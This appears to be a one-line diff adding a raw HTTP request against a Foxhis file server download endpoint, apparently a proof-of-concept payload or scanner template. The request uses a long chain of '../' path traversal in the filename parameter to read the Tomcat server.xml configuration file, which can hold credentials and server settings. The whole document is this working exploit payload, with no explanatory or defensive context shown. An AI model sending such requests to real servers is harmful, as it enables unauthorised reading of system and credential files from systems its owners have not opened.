@@ -1,0 +1,1 @@
+GET /FoxhisFileServer/action?method=download&filename=/../../../../../../../../../../../../tomcat/conf/server.xml HTTP/1.1
